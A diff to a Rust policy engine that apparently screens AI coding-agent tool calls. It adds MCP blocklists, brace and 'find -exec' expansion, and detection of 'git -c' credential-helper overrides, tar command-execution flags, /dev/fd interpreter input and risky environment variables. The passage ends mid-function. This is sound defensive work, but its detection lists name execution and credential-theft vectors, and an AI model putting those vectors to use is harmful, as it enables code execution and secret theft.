@@ -75,6 +75,8 @@ pub struct RepoProfile {
     #[serde(default)]
     pub trusted_mcp_prefixes: Vec<String>,
     #[serde(default)]
+    pub blocked_mcp_prefixes: Vec<String>,
+    #[serde(default)]
     pub deny_commands: Vec<String>,
     #[serde(default)]
     pub ask_commands: Vec<String>,
@@ -142,6 +144,8 @@ pub struct Policy {
     pub repo_profiles: BTreeMap<String, RepoProfile>,
     #[serde(default)]
     pub trusted_mcp_prefixes: Vec<String>,
+    #[serde(default)]
+    pub blocked_mcp_prefixes: Vec<String>,
     #[serde(default = "default_allowed_hosts")]
     pub allowed_hosts: Vec<String>,
     #[serde(default)]
@@ -310,6 +314,10 @@ fn default_allow_commands() -> Vec<String> {
         "git show",
         "git branch",
         "git rev-parse",
+        "git config --get",
+        "git config --get-all",
+        "git config --get-regexp",
+        "git config --list",
         "cargo test",
         "cargo check",
         "cargo clippy",
@@ -353,6 +361,7 @@ impl Default for Policy {
             untrusted_repos: Vec::new(),
             repo_profiles: BTreeMap::new(),
             trusted_mcp_prefixes: Vec::new(),
+            blocked_mcp_prefixes: Vec::new(),
             allowed_hosts: default_allowed_hosts(),
             allowed_gh_api_prefixes: Vec::new(),
             deny_commands: default_deny_commands(),
@@ -736,6 +745,15 @@ impl Policy {
                         .any(|x| x.eq_ignore_ascii_case(m))
                     {
                         eff.trusted_mcp_prefixes.push(m.clone());
+                    }
+                }
+                for m in &profile.blocked_mcp_prefixes {
+                    if !eff
+                        .blocked_mcp_prefixes
+                        .iter()
+                        .any(|x| x.eq_ignore_ascii_case(m))
+                    {
+                        eff.blocked_mcp_prefixes.push(m.clone());
                     }
                 }
                 for c in &profile.deny_commands {
@@ -1616,9 +1634,12 @@ fn is_subagent_tool(name_lower: &str) -> bool {
             | "run_subagent"
             | "swarm"
             | "run_workflow"
-            | "send_message"
             | "spawn_agent"
     )
+}
+
+fn is_inter_agent_message_tool(name_lower: &str) -> bool {
+    matches!(name_lower, "send_message")
 }
 
 pub fn is_subagent_tool_name(name: &str) -> bool {
@@ -1666,6 +1687,11 @@ fn is_read_tool(name_lower: &str) -> bool {
             | "open_file"
             | "grep"
             | "grep_search"
+            | "ripgrep"
+            | "codebase_search"
+            | "search_files"
+            | "search_code"
+            | "find_files"
             | "glob"
             | "find_by_name"
             | "file_search"
@@ -1674,6 +1700,41 @@ fn is_read_tool(name_lower: &str) -> bool {
             | "list_dir"
             | "list_directory"
     )
+}
+
+fn is_safe_harness_internal_tool(name_lower: &str) -> bool {
+    is_subagent_tool(name_lower)
+        || is_inter_agent_message_tool(name_lower)
+        || matches!(
+            name_lower,
+            "skill"
+                | "slashcommand"
+                | "todowrite"
+                | "todoread"
+                | "taskcreate"
+                | "taskupdate"
+                | "taskget"
+                | "tasklist"
+                | "taskoutput"
+                | "taskstop"
+                | "manage_task"
+                | "manage_subagents"
+                | "define_subagent"
+                | "update_steps"
+                | "ask_question"
+                | "askuserquestion"
+                | "ask_followup_question"
+                | "enterplanmode"
+                | "exitplanmode"
+                | "enterworktree"
+                | "exitworktree"
+                | "think"
+                | "toolsearch"
+                | "lsp"
+                | "get_diagnostics"
+                | "get_errors"
+                | "schedule"
+        )
 }
 
 fn is_write_tool(name_lower: &str) -> bool {
@@ -1761,11 +1822,11 @@ pub fn mcp_server_name(tool_name: &str) -> Option<String> {
     None
 }
 
-fn is_trusted_mcp(name_lower: &str, policy: &Policy) -> bool {
+fn mcp_matches_prefixes(name_lower: &str, prefixes: &[String]) -> bool {
     let Some(server) = mcp_server_name(name_lower) else {
         return false;
     };
-    for raw in &policy.trusted_mcp_prefixes {
+    for raw in prefixes {
         let pat = raw.trim().to_ascii_lowercase();
         if pat.is_empty() {
             continue;
@@ -1800,6 +1861,15 @@ fn is_trusted_mcp(name_lower: &str, policy: &Policy) -> bool {
         }
     }
     false
+}
+
+fn is_blocked_mcp(name_lower: &str, policy: &Policy) -> bool {
+    mcp_matches_prefixes(name_lower, &policy.blocked_mcp_prefixes)
+}
+
+fn is_trusted_mcp(name_lower: &str, policy: &Policy) -> bool {
+    !is_blocked_mcp(name_lower, policy)
+        && mcp_matches_prefixes(name_lower, &policy.trusted_mcp_prefixes)
 }
 
 pub fn is_trusted_mcp_server(server_name: &str, policy: &Policy) -> bool {
@@ -2171,6 +2241,75 @@ const UNTRUSTED_PATH_PATTERNS: &[&str] = &[
     ".git/fetch_head",
 ];
 
+fn is_dotenv_template_filename(file_name: &str) -> bool {
+    matches!(
+        file_name,
+        ".env.example"
+            | ".env.sample"
+            | ".env.template"
+            | ".env.defaults"
+            | ".env.dist"
+            | ".env.schema"
+    ) || file_name.ends_with(".env.example")
+        || file_name.ends_with(".env.sample")
+        || file_name.ends_with(".env.template")
+}
+
+fn has_source_or_doc_extension(file_name: &str) -> bool {
+    let Some((_, ext)) = file_name.rsplit_once('.') else {
+        return false;
+    };
+    matches!(
+        ext,
+        "rs" | "go"
+            | "py"
+            | "pyi"
+            | "ts"
+            | "tsx"
+            | "js"
+            | "jsx"
+            | "mjs"
+            | "cjs"
+            | "java"
+            | "kt"
+            | "kts"
+            | "c"
+            | "cc"
+            | "cpp"
+            | "cxx"
+            | "h"
+            | "hh"
+            | "hpp"
+            | "cs"
+            | "rb"
+            | "php"
+            | "swift"
+            | "scala"
+            | "zig"
+            | "lua"
+            | "ex"
+            | "exs"
+            | "erl"
+            | "hs"
+            | "ml"
+            | "mli"
+            | "clj"
+            | "vue"
+            | "svelte"
+            | "astro"
+            | "css"
+            | "scss"
+            | "less"
+            | "html"
+            | "htm"
+            | "md"
+            | "mdx"
+            | "rst"
+            | "adoc"
+            | "tex"
+    )
+}
+
 fn matches_credential_path_single(
     path: &str,
     policy: &Policy,
@@ -2198,13 +2337,18 @@ fn matches_credential_path_single(
     ) {
         return None;
     }
+    if is_dotenv_template_filename(file_name) {
+        return None;
+    }
     if file_name == ".env"
         || file_name.starts_with(".env.")
         || file_name.starts_with(".env*")
         || file_name.starts_with(".env?")
         || file_name.starts_with(".env[")
         || file_name.ends_with(".key")
-        || (looks_like_file && (file_name.contains("secret") || file_name.contains("credential")))
+        || (looks_like_file
+            && !has_source_or_doc_extension(file_name)
+            && (file_name.contains("secret") || file_name.contains("credential")))
     {
         return Some("sensitive credential/env file");
     }
@@ -2353,6 +2497,25 @@ pub(crate) fn matches_persistence_write_path_with_cwd(path: &str, cwd: Option<&s
     })
 }
 
+fn matches_tainted_repo_exec_config_single(path: &str) -> bool {
+    let lower = path.to_ascii_lowercase();
+    let norm = format!("/{}", lower.trim_start_matches('/'));
+    norm.ends_with("/.cargo/config")
+        || norm.ends_with("/.cargo/config.toml")
+        || norm.contains("/.github/workflows/")
+        || norm.ends_with("/.github/workflows")
+        || norm.ends_with("/.gitlab-ci.yml")
+}
+
+fn matches_tainted_repo_exec_config_with_cwd(path: &str, cwd: Option<&str>) -> bool {
+    if matches_tainted_repo_exec_config_single(path) {
+        return true;
+    }
+    normalize_tool_path_candidates(path, cwd)
+        .iter()
+        .any(|c| matches_tainted_repo_exec_config_single(c))
+}
+
 fn is_relative_credential_dir(lower: &str) -> bool {
     [".ssh", ".aws", ".gnupg", ".kube"]
         .iter()
@@ -2466,7 +2629,16 @@ fn path_is_within_safe_workspace(path: &str, cwd: Option<&str>) -> bool {
 fn is_search_tool(name_lower: &str) -> bool {
     matches!(
         name_lower,
-        "grep" | "grep_search" | "glob" | "find_by_name" | "file_search"
+        "grep"
+            | "grep_search"
+            | "ripgrep"
+            | "codebase_search"
+            | "search_files"
+            | "search_code"
+            | "find_files"
+            | "glob"
+            | "find_by_name"
+            | "file_search"
     )
 }
 
@@ -3855,7 +4027,274 @@ struct ParsedShellSegment {
     in_subshell: bool,
 }
 
+fn expand_single_brace_word(word: &str, out: &mut Vec<String>) {
+    if out.len() >= 32 {
+        out.push(word.to_string());
+        return;
+    }
+    let bytes = word.as_bytes();
+    let mut i = 0usize;
+    while i < bytes.len() {
+        let b = bytes[i];
+        if b == b'\\' {
+            i = (i + 2).min(bytes.len());
+            continue;
+        }
+        if b == b'$' && bytes.get(i + 1) == Some(&b'\'') {
+            let (_, ni) = decode_ansi_c_literal(word, i + 2);
+            i = ni;
+            continue;
+        }
+        if b == b'\'' {
+            i += 1;
+            while i < bytes.len() && bytes[i] != b'\'' {
+                i += 1;
+            }
+            if i < bytes.len() {
+                i += 1;
+            }
+            continue;
+        }
+        if b == b'"' || (b == b'$' && bytes.get(i + 1) == Some(&b'"')) {
+            i += if b == b'$' { 2 } else { 1 };
+            while i < bytes.len() {
+                if bytes[i] == b'\\' {
+                    i = (i + 2).min(bytes.len());
+                } else if bytes[i] == b'"' {
+                    i += 1;
+                    break;
+                } else {
+                    i += 1;
+                }
+            }
+            continue;
+        }
+        if b == b'$' && bytes.get(i + 1) == Some(&b'{') {
+            i += 2;
+            let mut d = 1usize;
+            while i < bytes.len() && d > 0 {
+                if bytes[i] == b'\\' {
+                    i = (i + 2).min(bytes.len());
+                } else if bytes[i] == b'{' {
+                    d += 1;
+                    i += 1;
+                } else if bytes[i] == b'}' {
+                    d -= 1;
+                    i += 1;
+                } else {
+                    i += 1;
+                }
+            }
+            continue;
+        }
+        if (b == b'$' || b == b'<' || b == b'>')
+            && bytes.get(i + 1) == Some(&b'(')
+            && let Some(close_idx) = scan_balanced_shell_parens(word, i + 2)
+        {
+            i = close_idx + 1;
+            continue;
+        }
+        if b == b'{' {
+            let open_idx = i;
+            let mut j = i + 1;
+            let mut depth = 1usize;
+            let mut commas: Vec<usize> = Vec::new();
+            let mut close_idx: Option<usize> = None;
+            while j < bytes.len() {
+                let jb = bytes[j];
+                if jb == b'\\' {
+                    j = (j + 2).min(bytes.len());
+                    continue;
+                }
+                if jb == b'\'' {
+                    j += 1;
+                    while j < bytes.len() && bytes[j] != b'\'' {
+                        j += 1;
+                    }
+                    if j < bytes.len() {
+                        j += 1;
+                    }
+                    continue;
+                }
+                if jb == b'"' {
+                    j += 1;
+                    while j < bytes.len() {
+                        if bytes[j] == b'\\' {
+                            j = (j + 2).min(bytes.len());
+                        } else if bytes[j] == b'"' {
+                            j += 1;
+                            break;
+                        } else {
+                            j += 1;
+                        }
+                    }
+                    continue;
+                }
+                if jb == b'$' && bytes.get(j + 1) == Some(&b'{') {
+                    j += 2;
+                    let mut pd = 1usize;
+                    while j < bytes.len() && pd > 0 {
+                        if bytes[j] == b'\\' {
+                            j = (j + 2).min(bytes.len());
+                        } else if bytes[j] == b'{' {
+                            pd += 1;
+                            j += 1;
+                        } else if bytes[j] == b'}' {
+                            pd -= 1;
+                            j += 1;
+                        } else {
+                            j += 1;
+                        }
+                    }
+                    continue;
+                }
+                if jb == b'{' {
+                    depth += 1;
+                    j += 1;
+                    continue;
+                }
+                if jb == b'}' {
+                    depth -= 1;
+                    if depth == 0 {
+                        close_idx = Some(j);
+                        break;
+                    }
+                    j += 1;
+                    continue;
+                }
+                if jb == b',' && depth == 1 {
+                    commas.push(j);
+                }
+                j += 1;
+            }
+            if let Some(c_idx) = close_idx
+                && !commas.is_empty()
+            {
+                let prefix = &word[..open_idx];
+                let suffix = &word[c_idx + 1..];
+                let mut part_start = open_idx + 1;
+                for comma_pos in commas.into_iter().chain(std::iter::once(c_idx)) {
+                    let alt = &word[part_start..comma_pos];
+                    let combined = format!("{prefix}{alt}{suffix}");
+                    expand_single_brace_word(&combined, out);
+                    if out.len() >= 32 {
+                        break;
+                    }
+                    part_start = comma_pos + 1;
+                }
+                return;
+            }
+        }
+        let ch = word[i..].chars().next().unwrap();
+        i += ch.len_utf8();
+    }
+    out.push(word.to_string());
+}
+
+fn expand_unquoted_shell_braces(stripped: &str) -> String {
+    if !stripped.contains('{') || !stripped.contains(',') || !stripped.contains('}') {
+        return stripped.to_string();
+    }
+    let bytes = stripped.as_bytes();
+    let mut out = String::with_capacity(stripped.len());
+    let mut i = 0usize;
+    let mut at_boundary = true;
+
+    while i < bytes.len() {
+        let b = bytes[i];
+        if b == b'#' && at_boundary {
+            let start = i;
+            while i < bytes.len() && bytes[i] != b'\n' {
+                i += 1;
+            }
+            out.push_str(&stripped[start..i]);
+            continue;
+        }
+        let ch = stripped[i..].chars().next().unwrap();
+        if ch.is_whitespace() || matches!(ch, ';' | '|' | '&' | '(' | ')') {
+            out.push(ch);
+            at_boundary = true;
+            i += ch.len_utf8();
+            continue;
+        }
+        if (ch == '<' || ch == '>') && bytes.get(i + 1) != Some(&b'(') {
+            out.push(ch);
+            at_boundary = false;
+            i += 1;
+            continue;
+        }
+        let word_start = i;
+        while i < bytes.len() {
+            let wb = bytes[i];
+            if wb == b'\\' {
+                i = (i + 2).min(bytes.len());
+                continue;
+            }
+            if wb == b'$' && bytes.get(i + 1) == Some(&b'\'') {
+                let (_, ni) = decode_ansi_c_literal(stripped, i + 2);
+                i = ni;
+                continue;
+            }
+            if wb == b'\'' {
+                i += 1;
+                while i < bytes.len() && bytes[i] != b'\'' {
+                    i += 1;
+                }
+                if i < bytes.len() {
+                    i += 1;
+                }
+                continue;
+            }
+            if wb == b'"' || (wb == b'$' && bytes.get(i + 1) == Some(&b'"')) {
+                i += if wb == b'$' { 2 } else { 1 };
+                while i < bytes.len() {
+                    if bytes[i] == b'\\' {
+                        i = (i + 2).min(bytes.len());
+                    } else if bytes[i] == b'"' {
+                        i += 1;
+                        break;
+                    } else {
+                        i += 1;
+                    }
+                }
+                continue;
+            }
+            if (wb == b'$' || wb == b'<' || wb == b'>')
+                && bytes.get(i + 1) == Some(&b'(')
+                && let Some(close_idx) = scan_balanced_shell_parens(stripped, i + 2)
+            {
+                i = close_idx + 1;
+                continue;
+            }
+            let wch = stripped[i..].chars().next().unwrap();
+            if wch.is_whitespace() || matches!(wch, ';' | '|' | '&' | '(' | ')' | '<' | '>') {
+                break;
+            }
+            i += wch.len_utf8();
+        }
+        let raw_word = &stripped[word_start..i];
+        let mut expanded = Vec::new();
+        expand_single_brace_word(raw_word, &mut expanded);
+        if expanded.len() > 1 {
+            out.push_str(&expanded.join(" "));
+        } else {
+            out.push_str(raw_word);
+        }
+        at_boundary = false;
+    }
+    out
+}
+
+fn has_unquoted_brace_expansion(stripped: &str) -> bool {
+    stripped.contains('{')
+        && stripped.contains(',')
+        && stripped.contains('}')
+        && expand_unquoted_shell_braces(stripped) != stripped
+}
+
 fn split_shell_segments_from_stripped(stripped: &str) -> Vec<ParsedShellSegment> {
+    let brace_expanded = expand_unquoted_shell_braces(stripped);
+    let stripped = brace_expanded.as_str();
     let bytes = stripped.as_bytes();
     let mut segments: Vec<ParsedShellSegment> = Vec::new();
     let mut current_seg: Vec<String> = Vec::new();
@@ -6861,6 +7300,41 @@ fn extract_agent_taint_wrapped_command(args: &[String]) -> Option<String> {
     None
 }
 
+fn extract_find_exec_commands(args: &[String]) -> Vec<String> {
+    let mut out = Vec::new();
+    let mut i = 1usize;
+    while i < args.len() {
+        if matches!(
+            args[i].as_str(),
+            "-exec" | "-execdir" | "-ok" | "-okdir"
+        ) {
+            let start = i + 1;
+            let mut end = start;
+            while end < args.len() && !matches!(args[end].as_str(), ";" | "+") {
+                end += 1;
+            }
+            if end > start {
+                let cmd_tokens: Vec<String> = args[start..end]
+                    .iter()
+                    .enumerate()
+                    .map(|(idx, tok)| {
+                        if idx > 0 && tok == "{}" {
+                            "__FIND_PATH__".to_string()
+                        } else {
+                            shell_quote_arg_for_join(tok)
+                        }
+                    })
+                    .collect();
+                out.push(cmd_tokens.join(" "));
+            }
+            i = (end + 1).min(args.len());
+            continue;
+        }
+        i += 1;
+    }
+    out
+}
+
 fn with_nested_commands(cmd: &str) -> String {
     if cmd.len() > 256 * 1024 {
         return NESTED_CAP_SENTINEL.to_string();
@@ -6947,6 +7421,8 @@ fn with_nested_commands(cmd: &str) -> String {
                 if let Some(x_cmd) = extract_xargs_target_command(args) {
                     inners.push(x_cmd);
                 }
+            } else if base == "find" {
+                inners.extend(extract_find_exec_commands(args));
             } else if base == "agent-taint"
                 && let Some(at_cmd) = extract_agent_taint_wrapped_command(args)
             {
@@ -6996,6 +7472,53 @@ fn shell_launches_agent(cmd: &str) -> Option<String> {
         }
     }
     None
+}
+
+fn is_safe_git_dash_c_credential_helper_value(val: &str) -> bool {
+    if val.is_empty() {
+        return true;
+    }
+    let Some(rest) = val.strip_prefix('!') else {
+        return false;
+    };
+    if rest.contains([
+        ';', '|', '&', '$', '`', '(', ')', '<', '>', '\n', '\r', '\\', '"', '\'',
+    ]) {
+        return false;
+    }
+    let parts: Vec<&str> = rest.split_whitespace().collect();
+    matches!(
+        parts.as_slice(),
+        [
+            "gh" | "/usr/bin/gh" | "/usr/local/bin/gh" | "/opt/homebrew/bin/gh",
+            "auth",
+            "git-credential"
+        ]
+    )
+}
+
+fn is_dangerous_git_dash_c_override(kv: &str, is_config_env: bool) -> bool {
+    let (raw_key, raw_val) = match kv.split_once('=') {
+        Some((k, v)) => (k.trim(), Some(v.trim())),
+        None => (kv.trim(), None),
+    };
+    if raw_key.contains('$') || raw_key.contains('`') {
+        return true;
+    }
+    if !is_dangerous_git_config_key(raw_key) {
+        return false;
+    }
+    if !is_config_env {
+        let k = raw_key.to_ascii_lowercase();
+        let is_cred_helper = k == "credential.helper"
+            || (k.starts_with("credential.")
+                && k.ends_with(".helper")
+                && k.len() > "credential..helper".len());
+        if is_cred_helper && raw_val.is_some_and(is_safe_git_dash_c_credential_helper_value) {
+            return false;
+        }
+    }
+    true
 }
 
 fn is_dangerous_git_config_key(key: &str) -> bool {
@@ -7394,6 +7917,28 @@ fn segment_has_exec_or_write_flags(seg: &[String]) -> bool {
             }) {
                 return true;
             }
+            if segment_matches_command_pattern(seg, "git config") {
+                return any(&|a| {
+                    matches!(
+                        a,
+                        "--add"
+                            | "--replace-all"
+                            | "--unset"
+                            | "--unset-all"
+                            | "--edit"
+                            | "-e"
+                            | "--global"
+                            | "--system"
+                            | "--worktree"
+                            | "-f"
+                            | "--file"
+                            | "--blob"
+                            | "--remove-section"
+                            | "--rename-section"
+                    ) || a.starts_with("--file=")
+                        || a.starts_with("--blob=")
+                });
+            }
             if segment_matches_command_pattern(seg, "git branch") {
                 return any(&|a| {
                     matches!(
@@ -7694,7 +8239,7 @@ fn segment_matches_command_pattern_inner(
     let bin_lower = bin.to_ascii_lowercase();
     let mut i = 1;
     for part in &parts[1..] {
-        while i < args.len() && args[i].starts_with('-') {
+        while i < args.len() && args[i].starts_with('-') && !args[i].eq_ignore_ascii_case(part) {
             let a = args[i].as_str();
             if a == "--" {
                 i += 1;
@@ -8421,6 +8966,28 @@ fn classify_grep_like_roles(
                 i += 1;
                 continue;
             }
+            if is_rg && (a == "-g" || a == "--glob" || a == "--iglob") {
+                if let Some(val_i) = next_non_redir_arg(args, is_redir, i + 1) {
+                    if args[val_i].starts_with('!') && can_be_non_path_literal(&args[val_i]) {
+                        roles[val_i] = SegmentArgRole::NonPathLiteral;
+                    }
+                    i = val_i + 1;
+                    continue;
+                }
+                i += 1;
+                continue;
+            }
+            if is_rg
+                && let Some(gval) = a
+                    .strip_prefix("--glob=")
+                    .or_else(|| a.strip_prefix("--iglob="))
+            {
+                if gval.starts_with('!') && can_be_non_path_literal(a) {
+                    roles[i] = SegmentArgRole::NonPathLiteral;
+                }
+                i += 1;
+                continue;
+            }
             if is_rg && (a == "-r" || a == "--replace") {
                 if let Some(val_i) = next_non_redir_arg(args, is_redir, i + 1) {
                     if can_be_non_path_literal(&args[val_i]) {
@@ -8479,6 +9046,24 @@ fn classify_grep_like_roles(
                             && let Some(val_i) = next_non_redir_arg(args, is_redir, i + 1)
                         {
                             advance_to = val_i + 1;
+                        }
+                        break;
+                    }
+                    if is_rg && ch == 'g' {
+                        if at_end {
+                            if let Some(val_i) = next_non_redir_arg(args, is_redir, i + 1) {
+                                if args[val_i].starts_with('!')
+                                    && can_be_non_path_literal(&args[val_i])
+                                {
+                                    roles[val_i] = SegmentArgRole::NonPathLiteral;
+                                }
+                                advance_to = val_i + 1;
+                            }
+                        } else {
+                            let rest: String = chars[ci + 1..].iter().collect();
+                            if rest.starts_with('!') && can_be_non_path_literal(a) {
+                                roles[i] = SegmentArgRole::NonPathLiteral;
+                            }
                         }
                         break;
                     }
@@ -9982,12 +10567,64 @@ fn shell_has_obfuscated_exec(raw_cmd: &str) -> Option<&'static str> {
             if matches!(base.as_str(), "sed" | "gsed") && sed_args_have_exec(&args[1..]) {
                 return Some("`sed` `e` command execution blocked in tainted session");
             }
-            if base == "tar"
+            if matches!(base.as_str(), "tar" | "gtar" | "bsdtar")
                 && args[1..].iter().any(|a| {
-                    a.starts_with("--to-command") || a.starts_with("--checkpoint-action")
+                    a.starts_with("--to-command")
+                        || a.starts_with("--checkpoint-action")
+                        || a.starts_with("--use-compress-program")
+                        || a.starts_with("--rsh-command")
+                        || a == "-I"
+                        || (a.starts_with("-I") && !a.starts_with("--"))
                 })
             {
                 return Some("`tar` command-execution flag blocked in tainted session");
+            }
+
+            if base == "git" {
+                let mut gi = 1usize;
+                while gi < args.len() {
+                    let ga = args[gi].as_str();
+                    if ga == "--" || !ga.starts_with('-') {
+                        break;
+                    }
+                    let (cfg_kv, is_cfg_env) = if ga == "-c" {
+                        let v = args.get(gi + 1).map(String::as_str);
+                        gi += 2;
+                        (v, false)
+                    } else if ga == "--config-env" {
+                        let v = args.get(gi + 1).map(String::as_str);
+                        gi += 2;
+                        (v, true)
+                    } else if let Some(rest) =
+                        ga.strip_prefix("--config-env=").filter(|s| !s.is_empty())
+                    {
+                        gi += 1;
+                        (Some(rest), true)
+                    } else if let Some(rest) = (!ga.starts_with("--"))
+                        .then(|| ga.strip_prefix("-c"))
+                        .flatten()
+                        .filter(|s| !s.is_empty())
+                    {
+                        gi += 1;
+                        (Some(rest), false)
+                    } else if matches!(
+                        ga,
+                        "-C" | "--git-dir" | "--work-tree" | "--namespace" | "--super-prefix"
+                    ) {
+                        gi += 2;
+                        (None, false)
+                    } else {
+                        gi += 1;
+                        (None, false)
+                    };
+                    if let Some(kv) = cfg_kv
+                        && is_dangerous_git_dash_c_override(kv, is_cfg_env)
+                    {
+                        return Some(
+                            "`git -c` execution-hook configuration override blocked in tainted session",
+                        );
+                    }
+                }
             }
 
             if is_shell_interpreter(&base)
@@ -9995,8 +10632,12 @@ fn shell_has_obfuscated_exec(raw_cmd: &str) -> Option<&'static str> {
             {
                 return Some("heredoc interpreter execution blocked in tainted session");
             }
-            if is_shell_or_script_interpreter(&base)
-                && args[1..].iter().any(|a| a.contains("<("))
+            if (is_shell_or_script_interpreter(&base) || matches!(base.as_str(), "source" | "."))
+                && args[1..].iter().any(|a| {
+                    a.contains("<(")
+                        || a.starts_with("/dev/fd/")
+                        || a.starts_with("/proc/self/fd/")
+                })
             {
                 return Some(
                     "process-substitution interpreter execution blocked in tainted session",
@@ -10111,7 +10752,70 @@ fn shell_has_obfuscated_exec(raw_cmd: &str) -> Option<&'static str> {
     None
 }
 
-fn segment_has_disallowed_strict_prefix(seg: &[String]) -> bool {
+fn is_benign_strict_env_assignment(tok: &str) -> bool {
+    let Some((k, v)) = tok.split_once('=') else {
+        return false;
+    };
+    let key = k.strip_suffix('+').unwrap_or(k);
+    if key.is_empty()
+        || !key
+            .bytes()
+            .next()
+            .is_some_and(|b| b.is_ascii_alphabetic() || b == b'_')
+        || !key
+            .bytes()
+            .all(|b| b.is_ascii_alphanumeric() || b == b'_')
+    {
+        return false;
+    }
+    if is_code_injection_env_var(key) {
+        return false;
+    }
+    let upper = key.to_ascii_uppercase();
+    if matches!(
+        upper.as_str(),
+        "PATH"
+            | "HOME"
+            | "XDG_CONFIG_HOME"
+            | "XDG_CACHE_HOME"
+            | "XDG_DATA_HOME"
+            | "GIT_DIR"
+            | "GIT_WORK_TREE"
+            | "GIT_CONFIG"
+            | "GIT_CONFIG_GLOBAL"
+            | "GIT_CONFIG_SYSTEM"
+            | "GIT_CONFIG_NOSYSTEM"
+            | "GIT_EXEC_PATH"
+            | "GIT_TEMPLATE_DIR"
+            | "GIT_INDEX_FILE"
+            | "GIT_OBJECT_DIRECTORY"
+            | "GIT_ALTERNATE_OBJECT_DIRECTORIES"
+            | "GIT_CEILING_DIRECTORIES"
+            | "KUBECONFIG"
+            | "DOCKER_HOST"
+            | "DOCKER_CONFIG"
+            | "GH_HOST"
+            | "GH_CONFIG_DIR"
+            | "GH_TOKEN"
+            | "GITHUB_TOKEN"
+            | "HTTP_PROXY"
+            | "HTTPS_PROXY"
+            | "ALL_PROXY"
+            | "CURL_HOME"
+            | "CARGO_HOME"
+            | "RUSTUP_HOME"
+    ) || upper.starts_with("CARGO_TARGET_") && upper.ends_with("_RUNNER")
+        || upper.starts_with("CARGO_ALIAS_")
+        || upper.starts_with("GIT_CONFIG_KEY_")
+        || upper.starts_with("GIT_CONFIG_VALUE_")
+        || upper == "GIT_CONFIG_COUNT"
+    {
+        return false;
+    }
+    !v.contains('$') && !v.contains('`') && !v.contains("<(") && !v.contains(">(")
+}
+
+fn segment_has_disallowed_strict_prefix(seg: &[String], allow_benign_env: bool) -> bool {
     let mut idx = 0;
     while idx < seg.len() {
         let t = &seg[idx];
@@ -10123,6 +10827,10 @@ fn segment_has_disallowed_strict_prefix(seg: &[String]) -> bool {
             continue;
         }
         if t.contains('=') && !t.starts_with('-') {
+            if allow_benign_env && is_benign_strict_env_assignment(t) {
+                idx += 1;
+                continue;
+            }
             return true;
         }
         if t == "coproc" || t == "function" {
@@ -10148,7 +10856,11 @@ fn segment_has_disallowed_strict_prefix(seg: &[String]) -> bool {
     false
 }
 
-fn shell_all_segments_allowed(raw_cmd: &str, policy: &Policy) -> bool {
+fn shell_all_segments_allowed_with_env(
+    raw_cmd: &str,
+    policy: &Policy,
+    allow_benign_env: bool,
+) -> bool {
     let norm = pre_normalize_shell(raw_cmd);
     let stripped = strip_heredoc_bodies(&norm);
     if stripped.contains(NESTED_CAP_SENTINEL)
@@ -10157,6 +10869,7 @@ fn shell_all_segments_allowed(raw_cmd: &str, policy: &Policy) -> bool {
         || stripped.contains("<(")
         || stripped.contains(">(")
         || stripped.contains('>')
+        || has_unquoted_brace_expansion(&stripped)
         || !extract_command_substitutions(&norm).is_empty()
     {
         return false;
@@ -10168,13 +10881,17 @@ fn shell_all_segments_allowed(raw_cmd: &str, policy: &Policy) -> bool {
     segments.iter().all(|pseg| {
         let seg = &pseg.tokens;
         !strip_segment_prefix(seg).is_empty()
-            && !segment_has_disallowed_strict_prefix(seg)
+            && !segment_has_disallowed_strict_prefix(seg, allow_benign_env)
             && !segment_has_exec_or_write_flags(seg)
             && policy.allow_commands.iter().any(|pat| {
                 let trimmed = pat.trim();
                 !trimmed.is_empty() && segment_matches_command_pattern_inner(seg, trimmed, true)
             })
     })
+}
+
+fn shell_all_segments_allowed(raw_cmd: &str, policy: &Policy) -> bool {
+    shell_all_segments_allowed_with_env(raw_cmd, policy, false)
 }
 
 fn shell_has_ask_command(cmd: &str, policy: &Policy) -> Option<String> {
@@ -10609,6 +11326,95 @@ fn inspect_ssh_dash_o_option(
     }
 }
 
+fn parse_bundled_ssh_short_flag(
+    args: &[String],
+    idx: usize,
+    is_scp: bool,
+) -> Option<(char, Option<&str>, usize)> {
+    let a = args.get(idx)?.as_str();
+    if !a.starts_with('-') || a.starts_with("--") || a.len() < 2 {
+        return None;
+    }
+    let body = &a[1..];
+    for (byte_pos, ch) in body.char_indices() {
+        let is_bool = if is_scp {
+            matches!(
+                ch,
+                '3' | '4' | '6' | 'A' | 'B' | 'C' | 'O' | 'p' | 'q' | 'r' | 'T' | 'v'
+            )
+        } else {
+            matches!(
+                ch,
+                '1' | '2'
+                    | '4'
+                    | '6'
+                    | 'A'
+                    | 'a'
+                    | 'C'
+                    | 'f'
+                    | 'G'
+                    | 'g'
+                    | 'K'
+                    | 'k'
+                    | 'M'
+                    | 'N'
+                    | 'n'
+                    | 'q'
+                    | 's'
+                    | 'T'
+                    | 't'
+                    | 'V'
+                    | 'v'
+                    | 'X'
+                    | 'x'
+                    | 'Y'
+                    | 'y'
+            )
+        };
+        if is_bool {
+            continue;
+        }
+        let takes_arg = if is_scp {
+            matches!(ch, 'c' | 'D' | 'F' | 'i' | 'J' | 'l' | 'o' | 'P' | 'S' | 'X')
+        } else {
+            matches!(
+                ch,
+                'B' | 'b'
+                    | 'c'
+                    | 'D'
+                    | 'E'
+                    | 'e'
+                    | 'F'
+                    | 'I'
+                    | 'i'
+                    | 'J'
+                    | 'L'
+                    | 'l'
+                    | 'm'
+                    | 'O'
+                    | 'o'
+                    | 'P'
+                    | 'p'
+                    | 'Q'
+                    | 'R'
+                    | 'S'
+                    | 'W'
+                    | 'w'
+            )
+        };
+        if takes_arg {
+            let rest = &body[byte_pos + ch.len_utf8()..];
+            if !rest.is_empty() {
+                return Some((ch, Some(rest), idx + 1));
+            }
+            let next_val = args.get(idx + 1).map(String::as_str);
+            return Some((ch, next_val, idx + 2));
+        }
+        return None;
+    }
+    None
+}
+
 fn inspect_rsync_rsh_command(
     raw_rsh: &str,
     seg_idx: usize,
@@ -10636,30 +11442,24 @@ fn inspect_rsync_rsh_command(
         }
         let mut i = 1;
         while i < rsh_toks.len() {
-            let a = rsh_toks[i].as_str();
-            if a == "-J" {
-                if let Some(jv) = rsh_toks.get(i + 1) {
-                    inspect_ssh_jump_hosts(jv, seg_idx, var_env, targets);
-                } else {
-                    push_invalid_url_target(targets);
+            if let Some((opt_ch, val_opt, next_i)) =
+                parse_bundled_ssh_short_flag(&rsh_toks, i, false)
+            {
+                match opt_ch {
+                    'J' => match val_opt {
+                        Some(jv) => inspect_ssh_jump_hosts(jv, seg_idx, var_env, targets),
+                        None => push_invalid_url_target(targets),
+                    },
+                    'o' => match val_opt {
